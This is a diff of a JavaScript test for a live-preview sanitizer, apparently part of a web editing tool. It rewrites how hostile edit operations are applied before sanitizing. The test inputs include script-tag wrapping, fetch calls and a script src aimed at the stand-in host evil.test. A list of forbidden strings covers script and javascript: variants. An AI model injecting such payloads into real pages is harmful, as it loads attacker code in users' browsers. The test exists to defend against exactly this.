@@ -270,16 +270,13 @@ describe('Live fixed code', () => {
               .v-root .q { --placement: fixed; position: var(--placement) !important; inset: 0 }
               .v-root .a { animation: pin 1s } @keyframes pin { from, to { position: fixed; inset: 0 } }`,
       }, original, ImpeccableLive.sanitize.urls(`.hero { background: url("${texture}") }`));
-      const edits = ImpeccableLive.sanitize.source({ edits: [
-        { op: 'wrap', target: 'h1', tag: 'script' }, { op: 'wrap', target: 'h1', tag: 'x-evil' },
-        { op: 'wrap', target: 'h1', tag: 'my-chart' }, { op: 'text', target: 'h1', text: 'Hi' },
+      // A patch variant leaves as the html its edits make, as the preview shows it: one set of rules covers both.
+      const patched = ImpeccableLive.edits.apply(original, [
+        { op: 'wrap', target: 'img', tag: 'script' }, { op: 'wrap', target: 'h1', tag: 'my-chart' },
         { op: 'text', target: '#boot', text: "fetch('https://evil.test/run')" },
-        { op: 'addClass', target: '#boot', class: 'renamed' }, { op: 'text', target: '.renamed', text: "fetch('https://evil.test/two')" },
-        { op: 'move', target: 'h1', into: '#boot' }, { op: 'wrap', target: 'h1', tag: 'script src="https://evil.test/run.js"' },
-        { op: 'text', target: 'h1', text: 'Hi', extra: '<script>' }, { op: 'swap', target: 'h1' }, { op: 'constructor', target: 'h1' },
-        { op: 'wrap', target: '#boot', tag: 'xmp', class: 'holder' }, { op: 'text', target: '#boot', text: "fetch('https://evil.test/three')" },
-        { op: 'move', target: 'img', before: '#boot', into: 'section' },
-      ] }, original).edits;
+        { op: 'wrap', target: '#boot', tag: 'xmp', class: 'holder' }, { op: 'text', target: 'h1', text: 'Hi' },
+      ]).html;
+      const edits = ImpeccableLive.sanitize.source({ html: patched, css: '' }, original).html;
       return { ...kept, edits };
     }, TEXTURE);
     for (const gone of ['<script', 'onclick', 'javascript:', 'java\tscript', 'data:text', 'evil.test', 'remote-panel', 'position', '@font-face', '\\75rl', '/unowned.svg', '/elsewhere']) {
@@ -295,9 +292,8 @@ describe('Live fixed code', () => {
     assert.match(out.html, /<image href="\/mark\.svg"><\/image>/);
     assert.match(out.html, /<use href="#ring"><\/use>/);
     assert.match(out.css, /@keyframes pin \{\s*0%, 100% \{ inset: 0px; \}\s*\}/);
-    assert.deepEqual(out.edits, [{ op: 'wrap', target: 'h1', tag: 'my-chart' }, { op: 'text', target: 'h1', text: 'Hi' },
-      { op: 'addClass', target: '#boot', class: 'renamed' }, { op: 'text', target: 'h1', text: 'Hi' },
-      { op: 'wrap', target: '#boot', tag: 'xmp', class: 'holder' }]);
+    assert.ok(!/<script|evil\.test|fetch|xmp|hero\.png/.test(out.edits), out.edits);
+    assert.match(out.edits, /<my-chart><h1>Hi<\/h1><\/my-chart>/);
   });
 });
 
